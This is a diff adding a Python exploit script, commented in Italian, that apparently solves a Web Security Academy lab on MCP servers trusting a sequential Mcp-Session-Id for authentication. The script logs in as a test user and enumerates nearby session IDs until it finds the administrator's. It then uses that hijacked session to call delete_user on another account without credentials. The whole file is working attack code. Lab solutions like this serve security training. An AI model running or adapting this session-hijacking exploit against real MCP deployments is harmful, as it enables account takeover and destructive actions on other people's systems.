@@ -1,0 +1,200 @@
+#!/usr/bin/env python3
+"""
+LAB 5 — MCP session ID used for authentication
+
+Obiettivo: eliminare l'utente carlos sfruttando session ID sequenziali e prevedibili.
+
+Vulnerabilità: il server verifica il token solo durante initialize e si affida esclusivamente all'header
+Mcp-Session-Id per le richieste successive. Essendo gli identificativi di sessione sequenziali,
+è possibile individuare quello di un altro utente senza possederne le credenziali.
+
+Uso:
+    python lab5_session_id_auth.py https://<ID>.web-security-academy.net
+    (opzione --range N: quanti ID verificare sotto il proprio, default 100)
+"""
+
+import argparse
+import json
+import re
+
+import requests
+
+MCP_HEADERS = {
+    "Content-Type": "application/json",
+    "Accept": "application/json, text/event-stream",
+}
+
+
+def parse_mcp(resp):
+    """Estrae il payload JSON-RPC dalla risposta (JSON o SSE)."""
+    text = resp.text
+    data_lines = [l[5:].strip() for l in text.splitlines() if l.startswith("data:")]
+    payload = data_lines[-1] if data_lines else text
+    try:
+        return json.loads(payload)
+    except ValueError:
+        return {"_raw": text}
+
+
+def mcp(session, base, body, auth=None, sid=None):
+    """Invia una richiesta JSON-RPC all'endpoint /mcp con eventuali header Authorization e Mcp-Session-Id."""
+    headers = dict(MCP_HEADERS)
+    if auth is not None:
+        headers["Authorization"] = "Bearer " + auth
+    if sid is not None:
+        headers["Mcp-Session-Id"] = str(sid)
+    resp = session.post(base + "/mcp", headers=headers, data=json.dumps(body))
+    return resp, parse_mcp(resp)
+
+
+def tool_text(parsed):
+    """Restituisce il testo dei contenuti o l'errore JSON-RPC."""
+    res = parsed.get("result")
+    if res and "content" in res:
+        return "\n".join(c.get("text", "") for c in res["content"])
+    return json.dumps(parsed.get("error", parsed))
+
+
+def web_login(session, base, username, password):
+    """Esegue l'autenticazione web gestendo il token CSRF."""
+    page = session.get(base + "/login").text
+    m = re.search(r'name="csrf" value="([^"]+)"', page)
+    if not m:
+        raise RuntimeError("Token CSRF non trovato nella pagina di login")
+    data = {"csrf": m.group(1), "username": username, "password": password}
+    return session.post(base + "/login", data=data)
+
+
+def read_api_key(session, base):
+    """Estrae la API key dalla pagina /my-account dell'utente autenticato."""
+    acct = session.get(base + "/my-account").text
+    m = re.search(r"API Key is:\s*([A-Za-z0-9]{20,})", acct)
+    if not m:
+        raise RuntimeError("API key non trovata su /my-account (login fallito?)")
+    return m.group(1)
+
+
+def lab_status(session, base):
+    """Verifica lo stato del laboratorio ('solved', 'notsolved', 'unknown')."""
+    home = session.get(base + "/").text
+    m = re.search(r"widgetcontainer-lab-status is-(solved|notsolved)", home)
+    return m.group(1) if m else "unknown"
+
+
+def rpc_initialize(rid=1):
+    return {
+        "jsonrpc": "2.0",
+        "id": rid,
+        "method": "initialize",
+        "params": {
+            "protocolVersion": "2025-06-18",
+            "capabilities": {},
+            "clientInfo": {"name": "demo-exploit", "version": "1.0"},
+        },
+    }
+
+
+def rpc_tools_call(name, arguments, rid=3):
+    return {
+        "jsonrpc": "2.0",
+        "id": rid,
+        "method": "tools/call",
+        "params": {"name": name, "arguments": arguments},
+    }
+
+
+def account_username(session, base, sid):
+    """Recupera lo username associato a un Mcp-Session-Id tramite get_account_details, oppure None."""
+    resp, parsed = mcp(
+        session, base, rpc_tools_call("get_account_details", {}, rid=9), sid=sid
+    )
+    if resp.status_code != 200:
+        return None
+    try:
+        return json.loads(tool_text(parsed)).get("username")
+    except (ValueError, AttributeError):
+        return None
+
+
+def main():
+    ap = argparse.ArgumentParser(description="Exploit Lab 5 - session ID auth")
+    ap.add_argument("url", help="URL base del lab")
+    ap.add_argument("--user", default="wiener")
+    ap.add_argument("--password", default="peter")
+    ap.add_argument(
+        "--range",
+        type=int,
+        default=100,
+        help="quanti ID provare sotto il proprio (default 100)",
+    )
+    args = ap.parse_args()
+    base = args.url.rstrip("/")
+
+    s = requests.Session()
+
+    # Passo 1: autenticazione web, recupero API key e inizializzazione della sessione MCP.
+    print("[*] Login web come", args.user, "...")
+    web_login(s, base, args.user, args.password)
+    api_key = read_api_key(s, base)
+
+    resp, _ = mcp(s, base, rpc_initialize(), auth=api_key)
+    my_sid = resp.headers.get("Mcp-Session-Id")
+    if my_sid is None:
+        print("[!] Il server non ha restituito Mcp-Session-Id.")
+        return
+    my_sid = int(my_sid)
+    print(
+        f"    La nostra Mcp-Session-Id: {my_sid}  (numero sequenziale -> prevedibile)"
+    )
+
+    # Passo 2: verifica dell'autenticazione basata sul solo Mcp-Session-Id.
+    print(
+        "\n[*] Verifica auth-solo-sessione (get_account_details senza Authorization):"
+    )
+    me = account_username(s, base, my_sid)
+    bogus = account_username(s, base, 100000)
+    print(
+        f"    nostra session ID  -> utente: {me}   (il server si fida della sola sessione)"
+    )
+    print(f"    session ID fasulla -> utente: {bogus} (sessione non valida)")
+
+    # Passo 3: ricerca a ritroso del session ID associato all'amministratore.
+    print(f"\n[*] Fuzzing delle session ID da {my_sid - 1} a {my_sid - args.range} ...")
+    admin_sid = None
+    for sid in range(my_sid - 1, my_sid - args.range - 1, -1):
+        user = account_username(s, base, sid)
+        if user and user != args.user:
+            print(f"    sessione attiva {sid} -> {user}")
+        if user == "administrator":
+            admin_sid = sid
+            break
+
+    if admin_sid is None:
+        print("[!] Nessuna sessione 'administrator' trovata — aumenta --range.")
+        return
+    print(f"[+] Trovata la session ID dell'amministratore: {admin_sid}")
+
+    # Passo 4: rimozione dell'utente target utilizzando il session ID individuato.
+    print(
+        f"\n[*] delete_user(carlos) con Mcp-Session-Id={admin_sid} e NESSUN Authorization ..."
+    )
+    _, res = mcp(
+        s,
+        base,
+        rpc_tools_call("delete_user", {"username": "carlos"}, rid=4),
+        sid=admin_sid,
+    )
+    print(f"    risposta del tool: {tool_text(res)}")
+
+    status = lab_status(s, base)
+    print(f"[+] Stato del lab: {status}")
+    if status == "solved":
+        print(
+            "\n==> LAB 5 RISOLTO: carlos eliminato impersonando l'admin via session ID."
+        )
+    else:
+        print("\n[!] Lab non ancora 'solved' — verifica manualmente.")
+
+
+if __name__ == "__main__":
+    main()
